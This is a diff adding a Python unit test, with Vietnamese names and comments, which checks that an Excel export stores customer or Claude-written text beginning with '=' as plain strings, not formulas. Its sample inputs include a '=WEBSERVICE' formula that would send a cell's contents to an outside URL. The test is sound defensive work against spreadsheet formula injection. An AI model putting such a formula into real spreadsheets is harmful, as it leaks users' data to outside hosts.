@@ -47,6 +47,23 @@ class XuatCase(unittest.TestCase):
         return openpyxl.load_workbook(export.OUT_DIR / ten)
 
 
+
+class TestChuBatDauBangDauBang(XuatCase):
+    """Review #4: chữ của khách / Claude mở đầu bằng "=" không được thành công thức Excel."""
+
+    def test_chu_khach_khong_thanh_cong_thuc(self):
+        self.dong[0].ten = '=WEBSERVICE("https://x/?"&S2)'
+        self.dong[0].ma = "=1+1"
+        ten = xuat.ghi(self.dong, self.kq, [], self.kq, self.dm,
+                       {"Nhận xét của Claude": "=HYPERLINK(\"x\")"}, "a.xlsx", HOM_NAY)
+        wb = self.doc(ten)
+        ws = wb["BOM"]
+        self.assertEqual(ws.cell(2, 2).value, '=WEBSERVICE("https://x/?"&S2)')
+        self.assertEqual(ws.cell(2, 2).data_type, "s")
+        self.assertEqual(ws.cell(2, 3).data_type, "s")
+        self.assertEqual(wb["Tóm tắt"].cell(1, 2).data_type, "s")
+        self.assertEqual(ws.cell(2, 20).data_type, "f")           # thành tiền vẫn là công thức
+
 class TestSlug(unittest.TestCase):
     def test_slug(self):
         self.assertEqual(xuat.slug("testbaogia.xlsx"), "testbaogia")
